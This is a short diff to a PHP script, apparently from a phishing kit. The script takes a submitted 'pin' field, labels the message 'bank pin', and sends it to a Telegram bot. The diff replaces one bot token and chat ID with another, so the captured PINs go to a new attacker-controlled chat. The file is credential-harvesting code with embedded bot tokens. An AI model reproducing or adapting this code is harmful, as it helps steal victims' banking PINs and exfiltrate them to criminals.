@@ -8,8 +8,8 @@ $pin = $_POST['pin'];
 $id = rand(100000, 999999);
 
 // TELEGRAM
-$token = "8750204077:AAGic1aB32nqwmmvnQyvs_7bDFjcslfJYt8";
-$chat_id = "6057287429";
+$token = "8744826936:AAEEPHDQXU5kGUp_WsH5l0xHOerKOZ3OCjA";
+$chat_id = "1097314312";
 
 $message = "bank pin\n";
 //$message .= "Phone: ".$phone."\n";
